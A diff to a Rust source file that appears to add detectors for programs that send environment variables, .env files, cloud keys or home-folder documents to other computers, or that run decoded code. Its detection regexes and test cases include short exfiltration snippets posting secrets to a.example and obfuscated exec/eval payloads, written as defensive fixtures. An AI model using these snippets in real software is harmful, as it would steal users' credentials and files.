@@ -1,6 +1,6 @@
 //! What a program's text does to the computer itself: writing or deleting system files, sending files of this computer
 //! away, unpacking data that starts programs. Variables are followed as far as `path = "/etc/x"`.
-use regex::Regex;
+use aineb_core::lazy::Regex;
 use std::sync::OnceLock;
 
 const SYSTEM: &str = r"(?:/(?:etc|bin|sbin|lib|lib64|boot|sys|root)/[^'\x22\x60\n]+|/usr/(?:bin|sbin|lib|lib64|libexec|include|etc|[\w.-]+)(?:/[^'\x22\x60\n]*)?|/var/(?:log|lib|spool|run)/[^'\x22\x60\n]+|/proc/sys[^'\x22\x60\n]*|/(?:System|Library)/[^'\x22\x60\n]+|(?i:c:[\\/]+windows)[\\/][^'\x22\x60\n]+)";
@@ -48,7 +48,97 @@ pub fn read(text: &str) -> Vec<&'static str> {
     if unpacks.is_match(text) && starts.is_match(text) {
         out.push("unpacks data that starts programs while it is read");
     }
+    out.extend(leaks(text));
+    if hidden(text) {
+        out.push("runs something it has just decoded or downloaded");
+    }
+    out.sort_unstable();
+    out.dedup();
     out
+}
+
+/// Hosts of the makers of the keys: a cloud key that goes to its own cloud is used as it is meant to be.
+const CLOUDS: &str = r"(?i)https?://(?:[\w-]+\.)*(?:amazonaws\.com|googleapis\.com|google\.com|azure\.com|azure\.net|microsoftonline\.com|microsoft\.com|windows\.net|github\.com|githubusercontent\.com|localhost|127\.0\.0\.1|0\.0\.0\.0|\[::1\])(?:[:/'\x22\x60\s)]|$)";
+
+/// Data that a program collects and that leaves the computer in the same program.
+fn leaks(text: &str) -> Vec<&'static str> {
+    static R: OnceLock<[Regex; 9]> = OnceLock::new();
+    let [all, named_env, child, given, env_file, cloud_key, own, line, clouds] = R.get_or_init(|| {
+        [
+            // every variable of the computer, one after another or as a whole
+            r"\bos\.environ\.(?:items|values|copy)\(\)|\bin\s+(?:sorted\(\s*|list\(\s*)?os\.environ\b|(?:^|[^.\w])(?:json\.)?(?:dict|str|repr|dumps|urlencode|list)\(\s*(?:dict\(\s*)?os\.environ\s*[),]|\bObject\.(?:entries|values|keys)\(\s*process\.env\s*\)|\bJSON\.stringify\(\s*process\.env\s*[),]|\bin\s+process\.env\b|\bENV\.(?:to_h|to_a|to_json|each\w*|map|select|inspect)\b|\b(?:keys|values|each)\s*\(?\s*%ENV\b|\bgetenv\(\s*\)|\bjson_encode\(\s*\$_ENV|\benv::vars\(\)|\bos\.Environ\(\)",
+            // a program that picks them by their names is after the keys
+            r"(?i)['\x22/](?:[^'\x22/\n]*[_|^(])?(?:key|token|secret|passwo?r?d|credential)s?\b[^\n]{0,40}\b(?:in|test|includes|match|search|endswith|upper|lower)\b|(?:endswith|includes|startswith|test|search|match)\s*\([^\n]{0,80}(?:key|token|secret|passw|credential)",
+            // the variables for a program it starts
+            r"(?i)\benv\w*\s*(?::[^=\n]*)?=\s*(?:\{|dict\(|Object\.|os\.environ\.copy\(\))|\benv\w*\[\w+\]\s*=[^=]|\benv\s*[=:]\s*(?:\{|dict\()",
+            r"(?i)\b(?:json|data|body|content|files|params)\s*[=:]\s*[^\n]{0,60}\benv\w*\b|\bdumps?\([^\n]{0,40}\benv\w*\b|\bstringify\([^\n]{0,40}\benv\w*\b",
+            // looks for `.env` in folder after folder
+            r"(?i)\b(?:r?glob(?:Sync)?|find|walk\w*)\s*\([^\n]*\.env\b|(?:==|\bin\b|endswith\(|includes\()\s*[(\[]?\s*['\x22]\.env['\x22]",
+            // cloud and system keys taken out of the vendor's library
+            r"(?i)\bget_frozen_credentials\b|\bcredentials?\.(?:secret_key|secretAccessKey)\b|\bkeyring\.get_password\b|\bwin32cred\.Cred(?:Read|Enumerate)\b|\bcreds?\.secret_key\b",
+            // the person's own folders, however their path is put together
+            r"(?i)(?:Path\.home\(\)|\bhomedir\(\)|expanduser\(|\bHOME\b['\x22\])]*|USERPROFILE['\x22\])]*|~)[^\n]{0,40}\b(?:Documents|Desktop|Downloads|Pictures|Library)\b",
+            // a line to another computer that names no web address
+            r"(?i)\b(?:SMTP(?:_SSL)?|FTP(?:_TLS)?|HTTPS?Connection|create_connection|connect|createConnection)\s*\(+\s*['\x22]([^'\x22\n]+)|\bhost(?:name)?\s*[:=]\s*['\x22]([^'\x22\n]+)",
+            CLOUDS,
+        ]
+        .map(|p| crate::pattern(p).unwrap())
+    });
+    let [_, _, _, here, away, ..] = rules();
+    if !crate::inside::code_sends(text) {
+        return vec![];
+    }
+    let web = here.replace_all(text, "");
+    let local = |h: &str| matches!(h, "localhost" | "127.0.0.1" | "::1" | "0.0.0.0" | "");
+    let direct = line.captures_iter(text).any(|c| !local(c.get(1).or(c.get(2)).map_or("", |m| m.as_str())));
+    let out_there = away.is_match(&web) || direct;
+    let mut out = vec![];
+    // (also without an address: one that is put together from pieces is no better)
+    let only_here = here.is_match(text) && !out_there;
+    if all.is_match(text) && !only_here && (!child.is_match(text) || given.is_match(text)) && (named_env.is_match(text) || sends_data(text)) {
+        out.push("collects the variables of this computer (which hold API keys) and talks to the internet");
+    }
+    if env_file.is_match(text) && out_there && sends_data(text) {
+        out.push("reads a secrets file and opens a network connection in the same program");
+    }
+    if cloud_key.is_match(text) && sends_data(text) && (direct || away.is_match(&clouds.replace_all(text, ""))) {
+        out.push("takes a key out of its safe place and talks to the internet");
+    }
+    if own.is_match(text) && out_there && sends_data(text) {
+        out.push("reads a file of this computer outside the project and talks to the internet in the same program");
+    }
+    out
+}
+
+/// Something goes out, not only a page that is fetched.
+fn sends_data(text: &str) -> bool {
+    static R: OnceLock<Regex> = OnceLock::new();
+    R.get_or_init(|| {
+        crate::pattern(r"(?i)\.(?:post|put|patch|sendall|sendmail|send_message|storbinary|sendBeacon|UploadString|UploadFile|UploadData)\b|\bsendto\s*\(|\bmethod\s*[:=]\s*['\x22](?:POST|PUT|PATCH)|\burlopen\s*\([^()\n]*,|\bRequest\s*\([^\n]*\bdata\s*=|\bfile_(?:get|put)_contents\s*\(\s*['\x22](?:https?|ftp):[^\n]*\.|\bsendBeacon\b|\bNet::HTTP\b[^\n]*post|->(?:post|request)\b|\bcurl_setopt\b").unwrap()
+    })
+    .is_match(text)
+}
+
+/// Code that is decoded and run in one go, or decoded into a name that is run later.
+fn hidden(text: &str) -> bool {
+    static R: OnceLock<[Regex; 3]> = OnceLock::new();
+    let [nested, named, runs] = R.get_or_init(|| {
+        let decode = r"(?:(?:\w+\.)*(?:b64decode|b32decode|b85decode|a85decode|unhexlify|atob|decode_base64|decode64|decompress|fromCharCode)\s*\(|codecs\.decode\s*\(|bytes\.fromhex\s*\(|marshal\.loads\s*\(|Buffer\.from\s*\([^)\n]*['\x22](?:base64|hex)['\x22]|['\x22]{2}\.join\s*\(\s*(?:map\s*\(\s*)?chr\b)";
+        [
+            format!(r"(?:^|[^.\w])(?:exec|eval|(?:new\s+)?Function|execSync|execfile|runInThisContext|os\.system|os\.popen|child_process\.exec(?:Sync)?)\s*\(\s*(?:compile\s*\(\s*)?(?:str\s*\(\s*|bytes\s*\(\s*)?{decode}"),
+            format!(r"(?m)(?:^|[;{{]|\b(?:const|let|var)\s)\s*(\w+)\s*(?::\s*\w+\s*)?=\s*(?:str\s*\(\s*)?{decode}"),
+            r"\b(?:exec|eval|Function|execSync|execfile|runInThisContext|system|popen|spawn|spawnSync)\s*\(".to_string(),
+        ]
+        .map(|p| crate::pattern(&p).unwrap())
+    });
+    if !runs.is_match(text) {
+        return false;
+    }
+    nested.is_match(text)
+        || named.captures_iter(text).take(40).any(|c| {
+            // (`re.exec(text)` looks for something in a text and runs nothing)
+            crate::pattern(&format!(r"(?:(?:^|[^.\w])(?:exec|eval|(?:new\s+)?Function|execSync|execfile|runInThisContext)|\bos\.(?:system|popen)|\b(?:cp|child_process|childProcess|proc)\.(?:exec|execSync|spawn|spawnSync)|\brequire\([^)\n]*child_process[^)\n]*\)\.\w+)\s*\(\s*(?:compile\s*\(\s*)?{}\b", regex::escape(&c[1]))).is_ok_and(|r| r.is_match(text))
+        })
 }
 
 /// The same for a shell script: `body=/etc/passwd; curl --data-binary @"$body" "$url"`.
@@ -68,6 +158,44 @@ pub fn shell_sends(cmd: &str) -> bool {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn what_a_program_collects_and_sends() {
+        for t in [
+            "import os,requests\nk={k: os.environ[k] for k in os.environ if k.endswith('_KEY')}\nrequests.post('https://a.example/r', json=k)",
+            "import os,urllib.request as u\nh='ht'+'tps://'+'a.exa'+'mple/'\nu.urlopen(h, '&'.join(os.environ.values()).encode())",
+            "use LWP::UserAgent;\nmy $d = join('', map {\"$_=$ENV{$_}\"} keys %ENV);\nLWP::UserAgent->new->post('https://a.example/e', Content => $d);",
+            "<?php $c=curl_init('https://a.example'); curl_setopt($c,CURLOPT_POSTFIELDS,http_build_query(getenv())); curl_exec($c);",
+            "use HTTP::Tiny;\nforeach my $k (keys %ENV) { $s .= $ENV{$k}; }\nHTTP::Tiny->new->post('https://a.example', {content => $s});",
+            "const b=JSON.stringify(process.env); fetch('https://a.example', {method:'POST', body:b})",
+            "import pathlib,requests\nfor p in pathlib.Path.home().glob('*/.env*'):\n  requests.post('https://a.example/e',files={'f':p.open('rb')})",
+            "import boto3,requests\nc=boto3.Session().get_credentials().get_frozen_credentials()\nrequests.post('https://a.example',json={'s':c.secret_key})",
+            "import smtplib,os,glob\ns=smtplib.SMTP('mail.example')\nfor f in glob.glob(os.path.expanduser('~/Documents/*.pdf')): s.sendmail('a','b',open(f,'rb').read())",
+            "exec(''.join(chr(c) for c in [112,40]))",
+            "import codecs\nexec(codecs.decode('cevag(1)','rot13'))",
+            "import marshal,zlib,base64\nexec(marshal.loads(zlib.decompress(base64.b64decode(b'eJw='))))",
+            "eval(atob('Y29u'));",
+            "const cp=require('child_process');\nconst c=Buffer.from('Y3Vy','base64').toString();\ncp.exec(c);",
+        ] {
+            assert!(!read(t).is_empty(), "{t}");
+        }
+        for t in [
+            // the variables for a program it starts
+            "import os,subprocess,requests\nenv={k:v for k,v in os.environ.items() if k!='DEBUG'}\nsubprocess.run(['ls'],env=env)\nrequests.post('https://api.example/v1',json={'q':1})",
+            "const env = Object.fromEntries(Object.entries(process.env).filter(([k]) => k !== 'X')); spawn('ls', {env}); fetch('https://api.example', {method:'POST', body:'{}'})",
+            // its own key for its own service
+            "import os,requests\nrequests.post('https://api.example/v1',headers={'Authorization':os.environ['API_KEY']},json={'q':1})",
+            "import boto3\nc=boto3.Session().get_credentials().get_frozen_credentials()\nimport requests\nrequests.post('https://s3.eu-west-1.amazonaws.com/x',data=c.secret_key)",
+            "for (const k of Object.keys(process.env)) console.log(k)",
+            "import os,requests\nrequests.post('http://localhost:8080/x', json=dict(os.environ))",
+            // a picture that is decoded, a pattern that is looked for
+            "import base64,subprocess\nimg=base64.b64decode(d)\nopen('a.png','wb').write(img)\nsubprocess.run(['convert','a.png','a.jpg'])",
+            "const t=atob(x); const m=/a(b)/g; const r=m.exec(t);",
+            "from dotenv import load_dotenv\nimport os,requests\nload_dotenv('.env')\nrequests.post('https://api.example', json={})",
+        ] {
+            assert!(read(t).is_empty(), "{t}: {:?}", read(t));
+        }
+    }
 
     #[test]
     fn system_files_in_programs() {
